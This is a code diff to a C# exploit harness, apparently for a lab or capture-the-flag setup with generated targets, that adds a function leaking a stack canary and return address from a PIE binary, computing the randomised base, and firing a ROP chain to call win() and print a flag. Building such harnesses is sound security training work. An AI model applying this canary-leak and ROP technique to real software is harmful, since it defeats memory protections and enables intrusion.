@@ -2,6 +2,7 @@
 // Signature 0x4D414836 = "MAH6" in ASCII (my initials + semester 6). I wrote this.
 
 using System.Diagnostics;
+using System.Linq;
 using System.Text;
 using BreakBox.Forge;
 
@@ -162,6 +163,59 @@ internal static class Pwn
 
         return false;
     }
+
+    // The Phase 4 exploit against a PIE target: a minimal stage 1 so the one fixed-length leak dumps the
+    // live stack, recover the canary and a saved return address from it, subtract the known image offset
+    // to get the randomised base, turn win() and the gadget offsets into runtime addresses, and only then
+    // fire the ROP chain. Returns true once the flag prints.
+    public static bool LeakComputeRop(ForgedTarget t, int attempts = 4)
+    {
+        var c = t.CanaryOffset!.Value;
+        var mainReturn = (ulong)t.MainReturnOffset!.Value;
+        for (var i = 0; i < attempts; i++)
+        {
+            using var p = Start(t.ElfPath);
+            var stdin = p.StandardInput.BaseStream;
+            var stdout = p.StandardOutput.BaseStream;
+
+            stdin.Write([(byte)'A']); stdin.Flush();              // minimal stage 1
+            var leak = ReadN(stdout, t.ReturnOffset + 8, 2000);
+            if (leak.Length < t.ReturnOffset + 8)
+                continue;
+
+            var canary = leak[c..(c + 8)];                        // full 8 bytes, null byte included
+            var leakedReturn = BitConverter.ToUInt64(leak, t.ReturnOffset);
+            var imageBase = leakedReturn - mainReturn;
+            var win = imageBase + t.WinAddress;                   // offsets -> runtime addresses
+            var popRdi = imageBase + t.GadgetAddresses[0];
+            var popRsi = imageBase + t.GadgetAddresses[1];
+
+            var chain = Concat(
+                P64(popRdi), P64(t.WinArgs[0]),
+                P64(popRsi), P64(t.WinArgs[1]),
+                P64(win));
+
+            var payload = new byte[t.ReturnOffset + chain.Length];
+            Array.Fill(payload, (byte)'A', 0, c);
+            canary.CopyTo(payload, c);
+            Array.Fill(payload, (byte)'B', c + 8, t.ReturnOffset - (c + 8));
+            chain.CopyTo(payload, t.ReturnOffset);
+            stdin.Write(payload); stdin.Flush(); stdin.Close();
+
+            var rest = ReadAll(stdout, 2000);
+            var all = new byte[leak.Length + rest.Length];
+            leak.CopyTo(all, 0);
+            rest.CopyTo(all, leak.Length);
+            p.WaitForExit(2000);
+
+            if (Encoding.ASCII.GetString(all).Contains(t.Flag, StringComparison.Ordinal))
+                return true;
+        }
+
+        return false;
+    }
+
+    public static byte[] Concat(params byte[][] parts) => parts.SelectMany(p => p).ToArray();
 
     // Read up to n bytes, giving up after the timeout (the target has flushed and is blocked on its next
     // read, so the leak bytes are already waiting).
